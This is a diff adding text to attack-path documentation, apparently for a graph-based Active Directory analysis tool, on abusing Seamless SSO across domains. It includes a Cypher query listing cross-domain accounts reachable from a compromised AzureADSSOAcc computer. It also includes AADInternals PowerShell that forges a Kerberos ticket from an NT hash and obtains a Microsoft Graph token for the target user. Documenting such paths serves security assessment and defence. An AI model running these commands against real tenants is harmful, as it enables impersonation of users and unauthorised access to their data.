@@ -174,6 +174,8 @@ RETURN p
 
 ## Cross Domain User Auth via SSSO
 
+Get all of the cross domain accounts that can be abused from a compromised AzureADSSOAcc computer
+
 ```
 MATCH p=(c:Computer) - [:DesktopSSOIdentityTransform] -> (:AZUser) - [:SyncedToADUser] -> (a:User)
 WHERE c.domain <> a.domain
@@ -182,11 +184,17 @@ RETURN p
 
 # Windows Abuse
 
+This step assumes that the NT hash of the AzureADSSO account has already been obtained. In this example, a token is acquired for Microsoft Graph, but any resource server will work as long asthe application is supported.
+
 ```
 Import-Module AADInternals
 $ticket = New-AADIntKerberosTicket -SidString <SID OF TARGET USER> -Hash <NT HASH OF COMPUTER ACCOUNT>
 $accessToken = Get-AADIntAccessTokenForMSGraph -KerberosTicket $ticket -Domain <DOMAIN OF COMPUTER ACCOUNT>
 ```
+
+# Known Issues
+
+This edge does not take conditional access into account. An Entra ID user may still be subject to other conditions being met (such as multi-factor authentication) before the AzureADSSOAcc can obtain a token for a synced user.
 
 # References
 
